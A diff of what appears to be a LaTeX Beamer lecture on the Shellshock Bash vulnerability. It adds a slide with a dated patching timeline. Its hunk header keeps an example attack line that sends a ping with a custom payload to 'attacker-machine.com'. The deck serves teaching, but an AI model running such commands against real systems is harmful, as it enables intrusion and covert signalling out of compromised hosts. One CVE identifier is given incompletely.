@@ -199,13 +199,31 @@ ping -c 1 -p [random string] attacker-machine.com
 \end{onlyenv}
 \end{frame}
 
-\section{Patching the bug}
-
-\section*{References}
+\section{The Aftermath}
 
 \begin{frame}
-\frametitle{References}
-\printbibliography
+\frametitle{Patching timeline}
+\begin{itemize}
+\item 2014-09-12: The bug is reported to the Bash development lead and to security contacts in big Linux distributions.
+\pause
+\item 2014-09-16: The patch is finalized.
+\pause
+\item 2014-09-24, 12pm: The vulnerability is announced.
+\pause
+\item 2014-09-24, 9pm: A new RCE is found in the parsing of imported functions and assigned CVE-7169.
+\pause
+\item 2014-09-25 Multiple complete patches are suggested.
+\pause
+\item 2014-09-26 Distributions roll out their own updates.
+\pause
+\item 2014-09-26 Bash releases a patch for the second parser bug.
+\pause
+\item 2014-09-25/27 More parser bugs are found.
+\pause
+\item 2014-09-27 Bash maintainer releases patch bash43-027 preventing bash from processing arbitrary environment variables.
+\pause
+\item 2014-10-01/05 Patches are released for the new parser bugs.
+\end{itemize}
 \end{frame}
 
 \end{document}
